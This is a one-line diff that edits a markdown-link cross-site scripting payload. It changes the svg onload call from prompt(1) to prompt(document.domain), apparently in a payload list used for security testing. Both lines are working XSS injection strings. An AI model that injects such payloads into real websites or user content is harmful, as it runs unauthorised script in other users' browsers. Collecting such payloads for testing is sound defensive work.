@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=prompt(1)>)
+[XSS]("><svg/onload=prompt(document.domain)>)
